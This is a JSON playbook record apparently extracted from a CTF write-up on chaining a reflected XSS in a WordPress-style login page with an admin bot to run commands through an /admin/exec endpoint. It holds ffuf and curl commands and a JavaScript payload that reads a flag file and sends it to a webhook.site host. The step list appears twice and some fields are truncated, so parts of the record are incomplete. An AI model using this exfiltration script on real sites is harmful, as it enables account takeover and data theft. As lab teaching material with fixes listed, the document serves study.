@@ -1,0 +1,270 @@
+{
+  "id": "nate-br-ethiopian-ctf-writeups-c0e2876f0ef2",
+  "technique_id": "TECH-7F631A32767E63AC",
+  "name": "XSS2Shell — Abyssinia Blog",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "xss",
+  "platform": "BunaByte",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "PHP",
+    "Node.js",
+    "WordPress"
+  ],
+  "description": "The site looks like WordPress. The question says: chain a pre-auth reflected XSS on the login page with the admin bot to reach RCE and take the flag. So the goal is not just to pop an alert. The goal is to run a command on the server as the admin.",
+  "concept": "Two small mistakes chained: 1. Reflected XSS: user input goes into the HTML without escaping. 2. A dangerous admin action is protected by a cookie that JavaScript can read, on the same origin as the XSS. So the XSS becomes the admin. Fix: escape the login error output. Use httpOnly cookies. Never run shell commands from an HTTP handler. Put the admin action behind a form with CSRF protection and re-authentication.",
+  "objective": "Reproduce the documented solution for XSS2Shell — Abyssinia Blog and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1. Look at the login page",
+    "2. Find the admin endpoint",
+    "2. Find the admin endpoint (command 2)",
+    "4. Do it the intended way (through the bot, not with the cookie)"
+  ],
+  "flag_method": {
+    "method": "The source documents the flag in the 'Flag' section.",
+    "location": "Flag",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Nate-br/ethiopian-ctf-writeups",
+    "url": "https://github.com/Nate-br/ethiopian-ctf-writeups/blob/d4d7fb1eb4726f6088db6b8db57db8802e6d1712/BunaByte/web/XSS2Shell%20—%20Abyssinia%20Blog.md",
+    "author": "Nate-br",
+    "license": "MIT",
+    "path": "BunaByte/web/XSS2Shell — Abyssinia Blog.md",
+    "commit": "d4d7fb1eb4726f6088db6b8db57db8802e6d1712",
+    "retrieved_at": "2026-11-27T10:22:06.799243+00:00",
+    "content_sha256": "e96a0ebef0d1859640170110ee78f558bfc097bde5517ed0fdfdc230b0dd2442",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "9e02c67a31fc7680b94dc0d47e626c867aa4e863960e70735ce9a3d50e3b7094",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 2,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 3,
+          "kind": "bash",
+          "error": "bash: line 3: `uid=1000(node) gid=1000(node) groups=1000(node)'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Nate-br/ethiopian-ctf-writeups/blob/d4d7fb1eb4726f6088db6b8db57db8802e6d1712/BunaByte/web/XSS2Shell%20—%20Abyssinia%20Blog.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Nate-br/ethiopian-ctf-writeups/blob/d4d7fb1eb4726f6088db6b8db57db8802e6d1712/BunaByte/web/XSS2Shell%20—%20Abyssinia%20Blog.md"
+  ],
+  "source_repository": "Nate-br/ethiopian-ctf-writeups",
+  "author": "Nate-br",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:22:06.799275+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "XSS2Shell — Abyssinia Blog",
+      "xss",
+      "BunaByte"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-look-at-the-login-page",
+      "phase": "analysis",
+      "title": "1. Look at the login page",
+      "action": "Open GET /wp-login.php?log=TEST. The word TEST comes back inside the error banner, unescaped. So log is the injection point. Try a small payload: The script runs in the page. No login needed. This is the pre-auth reflected XSS.",
+      "purpose": "",
+      "precondition": "",
+      "command": "/wp-login.php?log=",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. Find the admin endpoint",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-find-the-admin-endpoint",
+      "phase": "analysis",
+      "title": "2. Find the admin endpoint",
+      "action": "The site has very few routes: /, /wp-login.php, POST /submit-review, /drop, /config/.env, /style.css. A normal wordlist sweep found nothing new. The reason: the hidden route answers 403 without the cookie, so a sweep that filters on 404 sees nothing useful. Run the same sweep with the admin cookie and keep all status codes: Hit: /admin/exec. No cookie: 403 {\"error\":\"forbidden — admin only\"} With cookie, no cmd: 400 {\"error\":\"missing ?cmd= parameter\"} With cookie and cmd: command output. That is",
+      "purpose": "",
+      "precondition": "",
+      "command": "ffuf -u https://LAB/FUZZ -w words.txt \\\n     -H 'Cookie: token=<REDACTED_SECRET>' \\\n     -mc all -fc 404",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output.",
+      "next_step": "4. Do it the intended way (through the bot, not with the cookie)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-find-the-admin-endpoint-command-2",
+      "phase": "analysis",
+      "title": "2. Find the admin endpoint (command 2)",
+      "action": "The site has very few routes: /, /wp-login.php, POST /submit-review, /drop, /config/.env, /style.css. A normal wordlist sweep found nothing new. The reason: the hidden route answers 403 without the cookie, so a sweep that filters on 404 sees nothing useful. Run the same sweep with the admin cookie and keep all status codes: Hit: /admin/exec. No cookie: 403 {\"error\":\"forbidden — admin only\"} With cookie, no cmd: 400 {\"error\":\"missing ?cmd= parameter\"} With cookie and cmd: command output. That is",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -H 'Cookie: token=<REDACTED_SECRET>' \\\n       'https://LAB/admin/exec?cmd=id'\nuid=1000(node) gid=1000(node) groups=1000(node)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output.",
+      "next_step": "4. Do it the intended way (through the bot, not with the cookie)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-do-it-the-intended-way-through-the-bot-not-with-the-cookie",
+      "phase": "analysis",
+      "title": "4. Do it the intended way (through the bot, not with the cookie)",
+      "action": "Submit a login link that carries the payload. The bot opens it with the admin cookie set, the script calls /admin/exec on the same origin, and sends the output to a webhook. Script that runs in the admin's browser: Submit it: Result: the webhook got [REDACTED] from {target_ip} — the lab server's own address, so the flag came from the bot's browser session, not from us.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fetch('/admin/exec?cmd=' + encodeURIComponent('cat /app/flag.txt'))\n  .then(r => r.text())\n  .then(t => { new Image().src = 'https://webhook.site/TOKEN/?f=' + encodeURIComponent(t); });",
+      "language": "javascript",
+      "tool": "",
+      "expected": "output to a webhook.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-do-it-the-intended-way-through-the-bot-not-with-the-cookie-command-2",
+      "phase": "analysis",
+      "title": "4. Do it the intended way (through the bot, not with the cookie) (command 2)",
+      "action": "Submit a login link that carries the payload. The bot opens it with the admin cookie set, the script calls /admin/exec on the same origin, and sends the output to a webhook. Script that runs in the admin's browser: Submit it: Result: the webhook got [REDACTED] from {target_ip} — the lab server's own address, so the flag came from the bot's browser session, not from us.\n\nDocumented artifact:\nPOST /submit-review\nurl=http://localhost:1337/wp-login.php?log=",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "output to a webhook.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-look-at-the-login-page",
+      "phase": "analysis",
+      "title": "1. Look at the login page",
+      "action": "Open GET /wp-login.php?log=TEST. The word TEST comes back inside the error banner, unescaped. So log is the injection point. Try a small payload: The script runs in the page. No login needed. This is the pre-auth reflected XSS.",
+      "purpose": "",
+      "precondition": "",
+      "command": "/wp-login.php?log=",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. Find the admin endpoint",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-find-the-admin-endpoint",
+      "phase": "analysis",
+      "title": "2. Find the admin endpoint",
+      "action": "The site has very few routes: /, /wp-login.php, POST /submit-review, /drop, /config/.env, /style.css. A normal wordlist sweep found nothing new. The reason: the hidden route answers 403 without the cookie, so a sweep that filters on 404 sees nothing useful. Run the same sweep with the admin cookie and keep all status codes: Hit: /admin/exec. No cookie: 403 {\"error\":\"forbidden — admin only\"} With cookie, no cmd: 400 {\"error\":\"missing ?cmd= parameter\"} With cookie and cmd: command output. That is",
+      "purpose": "",
+      "precondition": "",
+      "command": "ffuf -u https://LAB/FUZZ -w words.txt \\\n     -H 'Cookie: token=<REDACTED_SECRET>' \\\n     -mc all -fc 404",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output.",
+      "next_step": "4. Do it the intended way (through the bot, not with the cookie)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-find-the-admin-endpoint-command-2",
+      "phase": "analysis",
+      "title": "2. Find the admin endpoint (command 2)",
+      "action": "The site has very few routes: /, /wp-login.php, POST /submit-review, /drop, /config/.env, /style.css. A normal wordlist sweep found nothing new. The reason: the hidden route answers 403 without the cookie, so a sweep that filters on 404 sees nothing useful. Run the same sweep with the admin cookie and keep all status codes: Hit: /admin/exec. No cookie: 403 {\"error\":\"forbidden — admin only\"} With cookie, no cmd: 400 {\"error\":\"missing ?cmd= parameter\"} With cookie and cmd: command output. That is",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -H 'Cookie: token=<REDACTED_SECRET>' \\\n       'https://LAB/admin/exec?cmd=id'\nuid=1000(node) gid=1000(node) groups=1000(node)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "output.",
+      "next_step": "4. Do it the intended way (through the bot, not with the cookie)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-do-it-the-intended-way-through-the-bot-not-with-the-cookie",
+      "phase": "analysis",
+      "title": "4. Do it the intended way (through the bot, not with the cookie)",
+      "action": "Submit a login link that carries the payload. The bot opens it with the admin cookie set, the script calls /admin/exec on the same origin, and sends the output to a webhook. Script that runs in the admin's browser: Submit it: Result: the webhook got [REDACTED] from {target_ip} — the lab server's own address, so the flag came from the bot's browser session, not from us.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fetch('/admin/exec?cmd=' + encodeURIComponent('cat /app/flag.txt'))\n  .then(r => r.text())\n  .then(t => { new Image().src = 'https://webhook.site/TOKEN/?f=' + encodeURIComponent(t); });",
+      "language": "javascript",
+      "tool": "",
+      "expected": "output to a webhook.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-do-it-the-intended-way-through-the-bot-not-with-the-cookie-command-2",
+      "phase": "analysis",
+      "title": "4. Do it the intended way (through the bot, not with the cookie) (command 2)",
+      "action": "Submit a login link that carries the payload. The bot opens it with the admin cookie set, the script calls /admin/exec on the same origin, and sends the output to a webhook. Script that runs in the admin's browser: Submit it: Result: the webhook got [REDACTED] from {target_ip} — the lab server's own address, so the flag came from the bot's browser session, not from us.\n\nDocumented artifact:\nPOST /submit-review\nurl=http://localhost:1337/wp-login.php?log=",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "output to a webhook.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "ffuf",
+    "curl"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:22:08.032136+00:00",
+  "updated_at": "2026-11-27T10:22:08.032158+00:00"
+}
